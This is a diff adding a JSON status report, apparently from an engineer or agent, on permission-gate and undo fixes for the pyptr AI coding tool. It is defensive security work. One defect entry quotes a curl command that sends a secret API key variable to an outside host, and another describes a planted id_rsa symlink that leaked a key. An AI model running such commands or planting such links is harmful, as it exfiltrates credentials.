@@ -1,0 +1,78 @@
+{
+ "files": [
+  "src/pyptr/_gate.py",
+  "src/pyptr/_undo.py",
+  "tests/test_gate.py",
+  "tests/test_undo.py"
+ ],
+ "code_lines": 2763,
+ "tests_passed": 1572,
+ "tests_failed": 0,
+ "lint_clean": true,
+ "defects_fixed": [
+  "Regression: protecting .pyptr/skills made skills unusable. `python .pyptr/skills/fit/scripts/run.py` asked at level 4 in auto (refused with nobody there), was refused outright for a skill in ~/.pyptr, and plan mode could not read a skill by path. Now plugins, agents, skills and prompts are free to read and to hand to an interpreter. Changes through curl -o, sed -i, truncate, cp, rm, > and tee still ask in the project and are refused in the home folder.",
+  "Importing a helper from a skill folder writes __pycache__, which the gate treated as a change of configuration. The import system may write there now; other code may not.",
+  "A deny rule python(secret:NAME) or python(category:secret) did not stop a command that sends the variable: `curl -H \"$LAB_API_KEY\" https://x.org` was asked about, not refused. It is refused now; an allow rule still covers only the reading.",
+  ".pyptr/SYSTEM.md, which replaces the system prompt, could be written in auto without a question. It is protected now, as gptr does.",
+  "Rules that can never match were accepted: python(secret:,), python(secret:A B), python(category:,), python(fn: ). They raise ConfigError now.",
+  "A policy whose reason is not text put that object into the Approval. It is made text.",
+  "In plan mode the gate allowed `EXPLAIN ANALYZE COPY t TO 'x.csv'` in peter.sql, which writes a file. It is refused now.",
+  "rewind(preview=True) over several calls was wrong: it said 'would be restored' for names and files the person had changed between two calls, which the real rewind then left alone. Names and files are exact now; an object changed by several calls is shown as 'would be restored, unless it was changed between the calls'. With nobody to confirm, the preview also names the outside files that would stay.",
+  "force=True could not follow a conflict: the plain rewind dropped the conflicting items, so they could never be restored. A rewind now remembers what it left; redo() takes it up, and rewind(force=True) then restores it.",
+  "Ctrl-C at the 'put back this file?' question left the objects of that call restored and the call still listed, so the next rewind reported a conflict. The redo of calls already undone was lost too. The question now comes before anything moves, and the redo stays.",
+  "A link created by one call and deleted by a later one was reported as a conflict when both were undone, because the restored link had a new time.",
+  "A kept copy replaced by a link would have been followed: a planted link to id_rsa put its content into a project file (reproduced). Kept copies must be regular files now.",
+  "Forged or damaged undo.json entries (null bytes, wrong types) raised ValueError or TypeError from rewind(). They are reported per file now.",
+  "A failed restore could leave a `<name>.pyptr-<pid>` file behind. It is removed now.",
+  "A kept folder that had become read-only made rewind() raise PermissionError after the objects were restored."
+ ],
+ "parity_lines": [
+  "Object sizes can be wrong by a factor of 100 and are not marked as estimates | done | undo uses P1's nbytes; test on undo.memory",
+  "A policy cannot be written with public names | done | plain dict or PermissionDenied; nonsense answers refuse with a reason; the docstring example still needs P5/K2",
+  "Events that let a hook change the input or answer a permission request are absent | needs K1, K2 | the gate side works with a stand-in; Run's Guard has no emit= and EVENTS has no permission_request yet",
+  "No rule can pre-approve a named secret variable | done | python(secret:NAME); as a deny rule it now also stops sending the variable",
+  "Model code can change provider keys, region and CLI folders without a question | done | every mode but yolo asks",
+  "Undo of files does not survive the end of the session | done | K1 has wired Checkpoints.keep(); tested through a real session and _store.resume()",
+  "No hook can answer an approval, and a policy cannot approve python code in manual mode | needs K1, K2 | the policy part is done; the hook part waits for emit= and the event name",
+  "Agent code can rewind another session without a question | done | tested through Session.rewind(): refused with nobody there; a preview is free",
+  "The approval does not say that a change cannot be undone | done | the reason names the object and why",
+  "Edits mode writes AGENTS.md and CLAUDE.md without asking | done | instruction files ask in edits mode; SYSTEM.md, skills and prompts are protected in every mode but yolo",
+  "risk() cannot use the live objects and gives text only | done | ns= and Risk.rows",
+  "Undo restores files outside the project without asking | done | Session.rewind() and redo() now pass confirm=, and the chat goes through them",
+  "A row claimed parity but does not hold: Model code cannot change settings, rules, trust, consent, hooks or credentials | done | provider variables ask",
+  "No conversation-only or workspace-only rewind, preview, force or full redo from code | done | K1 has added them to Session; preview and force are corrected here",
+  "README says a client can only read in manual mode, but it can create names | needs D | correct the README sentence",
+  "No /retry | done | P7 has added it",
+  "Fresh-process test of the first use of tempfile inside agent code | done | passes"
+ ],
+ "contract_changes": [
+  "def risk(code: str, *, kind: str = \"python\", ns: Mapping[str, Any] | None = None) -> Risk",
+  "Risk: field `rows: list[Row]` replaces `reasons: list[str]`; `reasons` is a read-only property",
+  "class Guard: new field `emit: Callable[..., list[dict[str, Any]]] | None = None`, before `notes`",
+  "policy(fn): fn(op: Op) -> dict | Verdict | None, the dict being {\"action\": \"allow\"|\"ask\"|\"deny\", \"reason\": str}; raising PermissionDenied denies with its message",
+  "Checkpoints.keep(self, folder: Path) -> None",
+  "Checkpoints.position: int and Checkpoints.places: dict[int, int]",
+  "Checkpoints.rewind(self, ns: dict[str, Any], to: int | None = None, *, force: bool = False, preview: bool = False, confirm: Callable[[str], bool] | None = None) -> RewindReport",
+  "Checkpoints.redo(self, ns: dict[str, Any], *, confirm: Callable[[str], bool] | None = None) -> RewindReport",
+  "New permission rule: python(secret:NAME[, NAME])",
+  "New event: permission_request (tool, summary, reason, detail, level, rule)"
+ ],
+ "needs_from_others": [
+  "K1, src/pyptr/_loop.py, Guard(...) near line 139: pass emit=session.emit, so that hooks can answer approvals.",
+  "K2, src/pyptr/_types.py: add \"permission_request\" to EVENTS (data: tool, summary, reason, detail, level, rule; a hook answers {\"decision\": \"allow\"} or {\"decision\": \"block\", \"reason\": ...}).",
+  "P5/K2, src/pyptr/_registry.py, policy() docstring: return {\"action\": \"deny\", \"reason\": \"Raw data stays as it is.\"} in place of Verdict, which is not public; name op.kind, op.target and op.detail, and say that python code comes as kind \"tool\", target \"python\".",
+  "K1, src/pyptr/_session.py, Session.rewind() docstring: after a rewind that left something, redo() first and then rewind(force=True). The question it asks could also name pyptr's own configuration.",
+  "D, README and docs: a client in manual mode can also create names; show python(secret:NAME), the policy dict and risk(...).rows."
+ ],
+ "concerns": [
+  "Size: 1,835 and 928 lines (2,763, not blank and no comments) against 2,553 at HEAD; my fixes added about 33. Still over budget.",
+  "A run of the other test files stopped at its limit of 30 failures. Rerunning the five files with most of them left three: two in test_plugins (a notice shown three times, not twice) and test_team::test_lines_of_text_show_only_the_team. None shows _gate or _undo in its trace. The other failures were in test_coach and test_docs, which I did not rerun; other engineers were changing the tree at the time.",
+  "An ask rule on a path written in the code asks twice: once for the code, once when the write happens. From reading the old code it did so before; I left it.",
+  "In manual mode, code that changes a provider variable asks twice: for the code, and at level 4 for the variable.",
+  "`git add .pyptr/skills/...` asks in auto, as it already did for agents and plugins.",
+  ".agents/skills, .claude/skills and .codex/skills are not protected in auto, although later sessions read them. gptr does not ask there either.",
+  "Undoing a call that made a new folder also removes files another program put into it during that call.",
+  "Not run on Windows or Linux."
+ ],
+ "notes": "I read the contract, both modules and the gptr sources for secrets, environment variables and path classes, then probed the unit with scripts and turned what broke into tests: 1,572 pass, 29 more than reported.\n\nThe main defect was a regression: protecting .pyptr/skills also blocked running and reading skills. The others are in previews, forced rewinds, interrupted questions, and kept undo files that somebody could tamper with.\n\nChoices where the contract was silent:\n- Skills, plugins, agents and prompts may be read and handed to an interpreter; only changes to them ask.\n- A rewind that leaves something keeps it for redo(), after which rewind(force=True) restores it. A plain second rewind still goes on to the call before.\n- For an object that several calls changed, a preview says \"unless it was changed between the calls\" instead of comparing contents.\n\nK1 had already wired keep(), confirm=, force= and preview=, so I added a test through real sessions: undo after a resume, and agent code refused when it rewinds another session. The permission_request hook has still only been tested with a stand-in."
+}
